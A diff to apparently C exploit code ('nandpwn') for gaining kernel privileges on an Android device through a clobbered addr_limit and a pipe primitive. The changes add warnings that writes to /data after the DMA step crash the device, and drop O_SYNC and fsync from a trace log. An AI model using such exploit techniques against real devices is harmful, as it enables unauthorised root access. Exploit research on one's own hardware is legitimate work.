@@ -209,6 +209,12 @@ int getprivs(unsigned long kstack, unsigned long vdso)
  * function in ring 0 and does NOT consult restart_block or sysenter_return.
  * Uses the pipe primitive end-to-end.
  *
+ * Also does NOT write to /data (or anywhere on the filesystem): any NAND
+ * write post-DMA kills the box, even from an exec'd clean root process
+ * (parent-session bench, 2026-12-24). The only sinks this function uses
+ * are the pipe primitive (anonymous, in-RAM) and safe_write() to stdout
+ * (the caller is expected to point stdout at adb or another non-NAND fd).
+ *
  * Preconditions:
  *   - thread_info.addr_limit at kstack+24 is 0xFFFFFFFF (DMA clobbered it)
  *   - pipe fds[] open
@@ -553,17 +559,22 @@ int main(int argc, char * argv[])
 	pipe(fds);
 
 	/* Trace gated on NANDPWN_TRACE=1. Without it, zero extra
-	 * post-DMA syscalls — identical to b946e21 behavior. */
+	 * post-DMA syscalls — identical to b946e21 behavior.
+	 *
+	 * HAZARD: parent-session bench evidence (2026-12-24) shows that
+	 * ANY write to /data post-DMA kills the box, even from an exec'd
+	 * clean root process. Setting NANDPWN_TRACE=1 therefore drives
+	 * the box toward a wedge for diagnostic value. Do not enable on
+	 * a run you need to survive. O_SYNC removed (was: 0x1000) because
+	 * forcing NAND flushes on every trace_mark was the fastest killer. */
 	{
 		char *tv = getenv("NANDPWN_TRACE");
 		if (tv && tv[0] == '1') {
 			trace_enabled = 1;
 			trace_fd = open("/data/local/tmp/nandpwn_trace.log",
-					O_WRONLY | O_CREAT | O_TRUNC | O_SYNC, 0644);
-			if (trace_fd >= 0) {
+					O_WRONLY | O_CREAT | O_TRUNC, 0644);
+			if (trace_fd >= 0)
 				write(trace_fd, "pre_dma\n", 8);
-				fsync(trace_fd);
-			}
 		}
 	}
 
